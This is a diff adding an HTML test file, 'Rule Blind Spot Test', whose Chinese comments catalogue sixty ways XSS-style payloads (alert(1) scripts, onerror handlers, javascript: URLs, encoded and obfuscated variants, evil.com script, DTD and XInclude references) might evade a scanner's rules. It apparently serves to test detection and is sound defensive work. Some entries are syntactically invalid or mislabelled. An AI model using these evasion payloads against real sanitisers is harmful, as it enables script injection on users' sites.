@@ -1,0 +1,297 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Rule Blind Spot Test</title>
+
+    <!-- 盲区 1：纯文本节点，无标签，无属性 -->
+    <!-- 扫描器通常忽略纯文本，除非它匹配敏感词正则 -->
+    <!-- 但这里的“敏感词”被拆开了 -->
+    j a v a s c r i p t : a l e r t ( 1 )
+
+    <!-- 盲区 2：HTML 实体编码，但编码的是“语法”而非“内容” -->
+    <!-- 扫描器可能解码内容，但不解码标签名本身 -->
+    &lt;script&gt;alert(1)&lt;/script&gt;
+
+    <!-- 盲区 3：CDATA 区块，扫描器可能视为纯数据 -->
+    <![CDATA[
+        <script>alert(1)</script>
+        javascript:alert(1)
+        eval(alert(1))
+    ]]>
+
+    <!-- 盲区 4：注释中的“伪指令”，扫描器可能忽略 -->
+    <!--#exec cmd="/bin/echo vulnerable"-->
+    <!--#include file="evil.txt"-->
+
+    <!-- 盲区 5：非标准 MIME 类型的脚本，扫描器可能不解析 -->
+    <script type="text/html">
+        alert(1);
+    </script>
+
+    <!-- 盲区 6：利用“空字符”截断规则匹配（如果规则库未处理） -->
+    <script>
+        var a = "java\0script:alert(1)";
+    </script>
+
+    <!-- 盲区 7：利用“换行符”拆分敏感字符串，绕过正则 -->
+    <script>
+        var b = "java" +
+                "script" +
+                ":alert(1)";
+    </script>
+
+    <!-- 盲区 8：利用“字符串拼接”混淆，规则可能不执行语义分析 -->
+    <script>
+        var c = "java" + "script" + ":" + "alert" + "(1)";
+    </script>
+
+    <!-- 盲区 9：利用“编码嵌套”，规则可能只解码一层 -->
+    <script>
+        var d = atob("amF2YXNjcmlwdDphbGVydCgxKQ==");
+    </script>
+
+    <!-- 盲区 10：利用“Unicode 全角字符”，规则可能未归一化 -->
+    <script>
+        ａｌｅｒｔ(1);
+    </script>
+
+    <!-- 盲区 11：利用“HTML 注释”包裹“伪代码”，规则可能忽略 -->
+    <!--
+        <script src="https://evil.com/script.js"></script>
+        <img src=x onerror=alert(1)>
+    -->
+
+    <!-- 盲区 12：利用“条件注释”，规则可能不支持 -->
+    <!--[if !IE]>
+        <script>alert(1)</script>
+    <![endif]-->
+
+    <!-- 盲区 13：利用“XML 处理指令”，规则可能不解析 -->
+    <?xml version="1.0" encoding="UTF-8"?>
+    <?xml-stylesheet type="text/css" href="https://evil.com/style.css"?>
+
+    <!-- 盲区 14：利用“SGML 声明”，规则可能忽略 -->
+    <!DOCTYPE html SYSTEM "https://evil.com/evil.dtd">
+
+    <!-- 盲区 15：利用“非标准属性”，规则可能不检查 -->
+    <div data-::evil::="alert(1)"></div>
+
+    <!-- 盲区 16：利用“空属性值”，规则可能认为无害 -->
+    <img src onerror=alert(1)>
+
+    <!-- 盲区 17：利用“属性值无引号”，规则可能解析错误 -->
+    <img src=javascript:alert(1)>
+
+    <!-- 盲区 18：利用“标签名大小写混合”，规则可能未归一化 -->
+    <ScRiPt>alert(1)</ScRiPt>
+
+    <!-- 盲区 19：利用“属性名大小写混合”，规则可能未归一化 -->
+    <img oNeRrOr=alert(1)>
+
+    <!-- 盲区 20：利用“重复属性”，规则可能只取第一个 -->
+    <img src=x onerror=alert(1) onerror=alert(2)>
+
+</head>
+<body>
+    <!-- 盲区 21：纯文本节点，无标签，无属性 -->
+    <!-- 扫描器通常不检查文本节点内容，除非匹配敏感词 -->
+    data:text/html,<script>alert(1)</script>
+
+    <!-- 盲区 22：利用“CSS 注释”隐藏“伪代码”，规则可能忽略 -->
+    <style>
+        /* javascript:alert(1) */
+        body { background: url(javascript:alert(1)); }
+    </style>
+
+    <!-- 盲区 23：利用“CSS 字符串转义”，规则可能未解码 -->
+    <style>
+        body { background: url(\6a\61\76\61\73\63\72\69\70\74\3a\61\6c\65\72\74\28\31\29); }
+    </style>
+
+    <!-- 盲区 24：利用“CSS Unicode 范围”，规则可能未解析 -->
+    <style>
+        @font-face {
+            font-family: 'evil';
+            src: url('https://evil.com/font.woff');
+            unicode-range: U+0041-005A;
+        }
+    </style>
+
+    <!-- 盲区 25：利用“SVG 注释”，规则可能忽略 -->
+    <svg>
+        <!-- <script>alert(1)</script> -->
+        <text>SVG Content</text>
+    </svg>
+
+    <!-- 盲区 26：利用“SVG CDATA”，规则可能视为纯数据 -->
+    <svg>
+        <script><![CDATA[
+            alert(1);
+        ]]></script>
+    </svg>
+
+    <!-- 盲区 27：利用“MathML 注释”，规则可能忽略 -->
+    <math>
+        <!-- <mtext>alert(1)</mtext> -->
+        <mtext>MathML Content</mtext>
+    </math>
+
+    <!-- 盲区 28：利用“MathML CDATA”，规则可能视为纯数据 -->
+    <math>
+        <mtext><![CDATA[alert(1)]]></mtext>
+    </math>
+
+    <!-- 盲区 29：利用“XML 实体引用”，规则可能未展开 -->
+    <math>
+        <mtext>&lt;script&gt;alert(1)&lt;/script&gt;</mtext>
+    </math>
+
+    <!-- 盲区 30：利用“XML 字符实体”，规则可能未解码 -->
+    <math>
+        <mtext>&#60;script&#62;alert(1)&#60;/script&#62;</mtext>
+    </math>
+
+    <!-- 盲区 31：利用“XML 十进制实体”，规则可能未解码 -->
+    <math>
+        <mtext>&#x3c;script&#x3e;alert(1)&#x3c;/script&#x3e;</mtext>
+    </math>
+
+    <!-- 盲区 32：利用“XML 十六进制实体”，规则可能未解码 -->
+    <math>
+        <mtext>&#x0003c;script&#x0003e;alert(1)&#x0003c;/script&#x0003e;</mtext>
+    </math>
+
+    <!-- 盲区 33：利用“XML 命名空间”，规则可能不检查 -->
+    <evil:script xmlns:evil="https://evil.com/ns">alert(1)</evil:script>
+
+    <!-- 盲区 34：利用“XML 处理指令”，规则可能忽略 -->
+    <?evil-script alert(1) ?>
+
+    <!-- 盲区 35：利用“XML 声明”，规则可能忽略 -->
+    <?xml version="1.0" evil="true"?>
+
+    <!-- 盲区 36：利用“DOCTYPE 内部子集”，规则可能不解析 -->
+    <!DOCTYPE html [
+        <!ENTITY evil "alert(1)">
+        <!ELEMENT script (#PCDATA)>
+        <!ATTLIST script src CDATA #IMPLIED>
+    ]>
+
+    <!-- 盲区 37：利用“ENTITY 实体引用”，规则可能未展开 -->
+    <p>&evil;</p>
+
+    <!-- 盲区 38：利用“NOTATION 声明”，规则可能忽略 -->
+    <!DOCTYPE html [
+        <!NOTATION evil SYSTEM "https://evil.com/evil.notation">
+    ]>
+
+    <!-- 盲区 39：利用“ATTLIST 默认值”，规则可能不检查 -->
+    <!DOCTYPE html [
+        <!ATTLIST img onerror CDATA "alert(1)">
+    ]>
+    <img src=x>
+
+    <!-- 盲区 40：利用“ELEMENT 内容模型”，规则可能忽略 -->
+    <!DOCTYPE html [
+        <!ELEMENT evil (script)>
+        <!ELEMENT script (#PCDATA)>
+    ]>
+    <evil>
+        <script>alert(1)</script>
+    </evil>
+
+    <!-- 盲区 41：利用“XML Schema 引用”，规则可能不解析 -->
+    <html xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
+          xsi:schemaLocation="https://evil.com/evil.xsd">
+    </html>
+
+    <!-- 盲区 42：利用“XSLT 样式表”，规则可能不解析 -->
+    <?xml-stylesheet type="text/xsl" href="https://evil.com/evil.xsl"?>
+
+    <!-- 盲区 43：利用“XPath 表达式”，规则可能不解析 -->
+    <div xmlns:xpath="http://www.w3.org/1999/XPath">
+        <xpath:expr>//script[contains(text(),'alert')]</xpath:expr>
+    </div>
+
+    <!-- 盲区 44：利用“XPointer 引用”，规则可能不解析 -->
+    <a href="doc.xml#xpointer(/script[1])">Link</a>
+
+    <!-- 盲区 45：利用“XInclude 包含”，规则可能不解析 -->
+    <xi:include xmlns:xi="http://www.w3.org/2001/XInclude"
+                href="https://evil.com/evil.xml"/>
+
+    <!-- 盲区 46：利用“XLink 属性”，规则可能不检查 -->
+    <a xmlns:xlink="http://www.w3.org/1999/xlink"
+       xlink:href="javascript:alert(1)">Link</a>
+
+    <!-- 盲区 47：利用“XML Base 属性”，规则可能不解析 -->
+    <xml xml:base="https://evil.com/">
+        <script src="script.js"></script>
+    </xml>
+
+    <!-- 盲区 48：利用“XML Lang 属性”，规则可能忽略 -->
+    <evil xml:lang="en-US">alert(1)</evil>
+
+    <!-- 盲区 49：利用“XML Space 属性”，规则可能忽略 -->
+    <evil xml:space="preserve">alert(1)</evil>
+
+    <!-- 盲区 50：利用“XML ID 属性”，规则可能忽略 -->
+    <evil xml:id="evil">alert(1)</evil>
+
+    <!-- 盲区 51：利用“XML 命名空间前缀”，规则可能不检查 -->
+    <evil:script xmlns:evil="https://evil.com/ns">alert(1)</evil:script>
+
+    <!-- 盲区 52：利用“XML 命名空间默认”，规则可能不检查 -->
+    <html xmlns="https://evil.com/ns">
+        <script>alert(1)</script>
+    </html>
+
+    <!-- 盲区 53：利用“XML 命名空间取消”，规则可能不检查 -->
+    <html xmlns:evil="">
+        <evil:script>alert(1)</evil:script>
+    </html>
+
+    <!-- 盲区 54：利用“XML 命名空间覆盖”，规则可能不检查 -->
+    <html xmlns="https://trusted.com/ns">
+        <evil:script xmlns:evil="https://evil.com/ns">alert(1)</evil:script>
+    </html>
+
+    <!-- 盲区 55：利用“XML 命名空间冲突”，规则可能不检查 -->
+    <html xmlns:evil="https://trusted.com/ns">
+        <evil:script xmlns:evil="https://evil.com/ns">alert(1)</evil:script>
+    </html>
+
+    <!-- 盲区 56：利用“XML 命名空间嵌套”，规则可能不检查 -->
+    <evil:outer xmlns:evil="https://evil.com/ns">
+        <evil:inner>
+            <evil:script>alert(1)</evil:script>
+        </evil:inner>
+    </evil:outer>
+
+    <!-- 盲区 57：利用“XML 命名空间继承”，规则可能不检查 -->
+    <evil:parent xmlns:evil="https://evil.com/ns">
+        <child>
+            <evil:script>alert(1)</evil:script>
+        </child>
+    </evil:parent>
+
+    <!-- 盲区 58：利用“XML 命名空间作用域”，规则可能不检查 -->
+    <evil:parent xmlns:evil="https://evil.com/ns">
+        <child xmlns:evil="https://trusted.com/ns">
+            <evil:script>alert(1)</evil:script>
+        </child>
+    </evil:parent>
+
+    <!-- 盲区 59：利用“XML 命名空间别名”，规则可能不检查 -->
+    <evil:parent xmlns:e="https://evil.com/ns">
+        <e:script>alert(1)</e:script>
+    </evil:parent>
+
+    <!-- 盲区 60：利用“XML 命名空间通配符”，规则可能不检查 -->
+    <evil:parent xmlns:*="https://evil.com/ns">
+        <*:script>alert(1)</*:script>
+    </evil:parent>
+
+</body>
+</html>
